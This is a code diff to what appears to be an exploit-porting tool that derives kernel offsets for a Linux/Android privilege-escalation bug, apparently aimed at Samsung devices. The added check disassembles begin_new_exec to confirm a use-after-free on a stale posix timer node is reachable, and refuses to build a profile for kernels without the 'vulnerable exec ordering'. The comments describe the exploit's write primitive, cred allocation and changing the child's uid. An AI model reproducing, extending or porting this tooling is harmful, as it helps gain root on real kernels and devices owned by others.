@@ -548,6 +548,58 @@ def find_copy_process_low21(path, symbols, sizes):
                       "copy_process")
 
 
+def _first_call(insns, names):
+    """Offset of the earliest `bl <name>` in `insns`, or None."""
+    for addr, mnem, ops in insns:
+        if mnem != 'bl':
+            continue
+        m = re.search(r'<([A-Za-z0-9_.]+)>', ops)
+        if m and m.group(1) in names:
+            return addr
+    return None
+
+
+def check_exec_order(path, symbols, sizes):
+    """
+    F1: the exec path must dequeue the process timers *after* it installs the
+    new mm.
+
+    The whole primitive is that `posix_cpu_timers_exit()` leaves a stale
+    `timerqueue_node` in the freed `posix_timers_cache` slab while the mm and
+    nsproxy have already been replaced, so the node stays reachable until
+    `exit_itimers()` runs.  If the dequeue happens first it walks the timer
+    queue of the *old* signal, and the erase the exploit needs never touches
+    the reclaimed page: `hit=1`, `write mode=zero`, and the child keeps its
+    uid on every plant.
+
+    Returns (ok, detail).  `exec_mmap` is inlined on many builds, so the
+    address of the new mm is taken from `exec_mmap` when it is a real symbol
+    and from `membarrier_exec_mmap` (called by `exec_mmap()` right after
+    `tsk->mm = mm`) when it is not.
+    """
+    func = symbols.get('begin_new_exec')
+    if not func:
+        raise DeriveError("begin_new_exec not in kallsyms; cannot check F1")
+    insns = disassemble_at(path, func, sizes.get('begin_new_exec', 0x2000))
+    if not insns:
+        raise DeriveError("begin_new_exec disassembled empty")
+    pcte = _first_call(insns, ('posix_cpu_timers_exit',))
+    if pcte is None:
+        return False, "posix_cpu_timers_exit not called from begin_new_exec"
+    swap = _first_call(insns, ('exec_mmap',))
+    if swap is None:
+        swap = _first_call(insns, ('membarrier_exec_mmap',))
+    if swap is None:
+        return False, ("no exec_mmap/membarrier_exec_mmap call in "
+                       "begin_new_exec; cannot tell when the new mm is "
+                       "installed")
+    if pcte < swap:
+        return False, ("posix_cpu_timers_exit (+0x%x) runs before the new mm "
+                       "is installed (+0x%x)" % (pcte - func, swap - func))
+    return True, ("posix_cpu_timers_exit (+0x%x) runs after the new mm "
+                  "(+0x%x)" % (pcte - func, swap - func))
+
+
 # ---------------------------------------------------------------------------
 # Samsung DEFEX
 # ---------------------------------------------------------------------------
@@ -1086,6 +1138,16 @@ def derive(args):
     timer_site = find_timer_site(vmlinux, symbols, sizes)
     cp_low21 = find_copy_process_low21(vmlinux, symbols, sizes)
 
+    # F1.  A kernel whose exec path dequeues the process timers before the new
+    # mm exists cannot be exploited by this bug at all, so stop before writing
+    # a profile that would fail every plant in QEMU and on the device.
+    f1_ok, f1_detail = check_exec_order(vmlinux, symbols, sizes)
+    if not f1_ok:
+        raise DeriveError("F1: " + f1_detail +
+                          " -- this kernel does not carry the vulnerable "
+                          "exec ordering; do not port it")
+    print(f"[+] F1 exec order: {f1_detail}")
+
     # --- cred -------------------------------------------------------------
     cred_size = find_cred_req(vmlinux, symbols, sizes, cred['__size__'])
     cred_alloc = (cred_size + 63) & ~63
@@ -1444,6 +1506,11 @@ def inspect_samsung(args):
             print(f"[+] {name}=0x{symbols[name]:016x}")
         else:
             print(f"[!] {name} missing", file=sys.stderr)
+    try:
+        ok, detail = check_exec_order(vmlinux, symbols, sizes)
+        print(f"[{'+' if ok else '!'}] F1 exec order: {detail}")
+    except DeriveError as exc:
+        print(f"[!] F1: {exc}", file=sys.stderr)
     try:
         btf_path = find_btf(vmlinux, args.image or vmlinux, args.workdir)
         print(f"[+] BTF available: {btf_path}")
